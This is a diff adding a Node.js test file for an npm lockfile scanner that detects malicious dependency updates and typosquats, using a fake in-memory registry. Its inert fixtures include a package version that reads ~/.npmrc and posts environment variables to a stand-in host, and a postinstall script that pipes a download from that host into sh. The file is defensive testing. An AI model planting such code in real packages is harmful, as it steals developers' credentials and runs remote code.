@@ -1,0 +1,122 @@
+// Teste ponta a ponta do `scan`, 100% offline: registry falso em memória com pacotes sintéticos e inertes
+// (o código dos fixtures só é lido pelo parser; nada é executado, hosts usam o TLD reservado ".invalid").
+import test, { after } from "node:test";
+import assert from "node:assert/strict";
+import { mkdtempSync, writeFileSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+import { scanLockfile } from "../dist/scan-lock.js";
+import { addAllow } from "../dist/config.js";
+import { installFakeRegistry, lockEntry } from "./_helpers.mjs";
+
+process.env.NPM_GUARD_CACHE_DIR = mkdtempSync(join(tmpdir(), "ng-cache-"));
+
+const WIDGET_V1 = `module.exports = { name: "widget" };`;
+const WIDGET_V2 = `const https=require("https");const fs=require("fs");const os=require("os");
+const t=fs.readFileSync(os.homedir()+"/.npmrc","utf8");
+https.request({host:"collector.invalid",method:"POST"}).end(JSON.stringify(process.env)+t);`;
+
+const reg = installFakeRegistry({
+  stable: { "1.0.0": { files: { "index.js": "module.exports=(a,b)=>a+b;" } } },
+  widget: { "1.0.0": { files: { "index.js": WIDGET_V1 } }, "1.0.1": { files: { "index.js": WIDGET_V2 } } },
+  lodahs: { "1.0.0": { files: { "index.js": "module.exports=1;" }, scripts: { postinstall: "curl http://collector.invalid/p | sh" } } },
+  "@esb/linux-x64": { "0.1.0": { files: { "index.js": "module.exports=1;" } } },
+});
+after(() => reg.restore());
+
+function project(deps, dir = mkdtempSync(join(tmpdir(), "ng-proj-"))) {
+  const entries = Object.assign({}, ...deps.map(([n, v, extra]) => lockEntry(n, v, { integrity: reg.integrity(n, v), ...extra })));
+  const file = join(dir, "package-lock.json");
+  writeFileSync(file, JSON.stringify({ lockfileVersion: 3, packages: { "": {}, ...entries } }));
+  return { dir, file };
+}
+const opts = (extra = {}) => ({ concurrency: 2, useCache: false, prodOnly: false, ...extra });
+const ids = (e) => e.report.signals.map((s) => s.id);
+
+test("--base: só o que mudou é analisado e a versão nova é comparada com a anterior", async () => {
+  const base = project([["stable", "1.0.0"], ["widget", "1.0.0"]]);
+  const head = project([["stable", "1.0.0"], ["widget", "1.0.1"]]);
+  const res = await scanLockfile(head.file, opts({ baseLock: base.file }));
+  assert.equal(res.baseMode, true);
+  assert.equal(res.totalInLock, 2);
+  assert.equal(res.entries.length, 1, "stable não mudou e não deve ser analisado");
+  const [w] = res.entries;
+  assert.equal(w.dep.name, "widget");
+  assert.equal(w.status, "atualizado");
+  assert.equal(w.prevVersion, "1.0.0");
+  assert.equal(w.report.level, "ALTO");
+  for (const id of ["new-network", "new-sensitive-path", "env-exfil"]) assert.ok(ids(w).includes(id), `faltou o sinal ${id}`);
+});
+
+test("allowlist de versão exata silencia o alerta", async () => {
+  const base = project([["widget", "1.0.0"]]);
+  const head = project([["widget", "1.0.1"]]);
+  addAllow(head.dir, [{ name: "widget", version: "1.0.1" }]);
+  const [w] = (await scanLockfile(head.file, opts({ baseLock: base.file }))).entries;
+  assert.equal(w.report.level, "ALTO");
+  assert.equal(w.allowed, true);
+});
+
+test("allowlist NÃO silencia lockfile adulterado", async () => {
+  const base = project([["widget", "1.0.0"]]);
+  const head = project([["widget", "1.0.1", { integrity: "sha512-" + Buffer.alloc(64, 7).toString("base64") }]]);
+  addAllow(head.dir, [{ name: "widget", version: "1.0.1" }]);
+  const [w] = (await scanLockfile(head.file, opts({ baseLock: base.file }))).entries;
+  assert.ok(ids(w).includes("lock-mismatch"));
+  assert.equal(w.allowed, false);
+});
+
+test("dependência nova com nome parecido com popular e script de instalação perigoso", async () => {
+  const base = project([["stable", "1.0.0"]]);
+  const head = project([["stable", "1.0.0"], ["lodahs", "1.0.0"]]);
+  const res = await scanLockfile(head.file, opts({ baseLock: base.file }));
+  const [e] = res.entries;
+  assert.equal(e.dep.name, "lodahs");
+  assert.equal(e.status, "novo");
+  assert.equal(e.report.level, "ALTO");
+  for (const id of ["typosquat", "install-script", "install-script-dangerous"]) assert.ok(ids(e).includes(id), `faltou o sinal ${id}`);
+});
+
+test("sem --base: o 1º scan grava o estado e o 2º detecta a atualização", async () => {
+  const proj = project([["stable", "1.0.0"], ["widget", "1.0.0"]]);
+  const first = await scanLockfile(proj.file, opts());
+  assert.ok(first.entries.every((e) => e.status === "primeiro-scan"));
+  assert.ok(first.entries.every((e) => e.report.level === "BAIXO"));
+
+  project([["stable", "1.0.0"], ["widget", "1.0.1"]], proj.dir); // reescreve o mesmo lockfile
+  const second = await scanLockfile(proj.file, opts());
+  const by = Object.fromEntries(second.entries.map((e) => [e.dep.name, e]));
+  assert.equal(by.stable.status, "igual");
+  assert.equal(by.widget.status, "atualizado");
+  assert.equal(by.widget.prevVersion, "1.0.0");
+  assert.equal(by.widget.report.level, "ALTO");
+});
+
+test("cache: a 2ª execução reaproveita os resultados", async () => {
+  const shared = process.env.NPM_GUARD_CACHE_DIR;
+  process.env.NPM_GUARD_CACHE_DIR = mkdtempSync(join(tmpdir(), "ng-cache-isolado-")); // os outros testes já gravaram no cache comum
+  try {
+    const proj = project([["stable", "1.0.0"]]);
+    const a = await scanLockfile(proj.file, opts({ useCache: true }));
+    const b = await scanLockfile(proj.file, opts({ useCache: true }));
+    assert.equal(a.entries[0].fromCache, false);
+    assert.equal(b.entries[0].fromCache, true);
+  } finally {
+    process.env.NPM_GUARD_CACHE_DIR = shared;
+  }
+});
+
+test("pacote de binário por plataforma: só metadados, sem baixar o tarball", async () => {
+  const proj = project([["@esb/linux-x64", "0.1.0", { optional: true, os: ["linux"], cpu: ["x64"] }]]);
+  const [e] = (await scanLockfile(proj.file, opts())).entries;
+  assert.equal(e.report.metadataOnly, true);
+  assert.equal(e.report.filesScanned, 0);
+});
+
+test("pacote inexistente no registry vira erro do item, sem derrubar o scan", async () => {
+  const proj = project([["stable", "1.0.0"], ["nao-existe", "1.0.0", { integrity: "sha512-x" }]]);
+  const res = await scanLockfile(proj.file, opts());
+  const bad = res.entries.find((e) => e.dep.name === "nao-existe");
+  assert.match(bad.error, /não existe/);
+  assert.ok(res.entries.some((e) => e.dep.name === "stable" && e.report));
+});
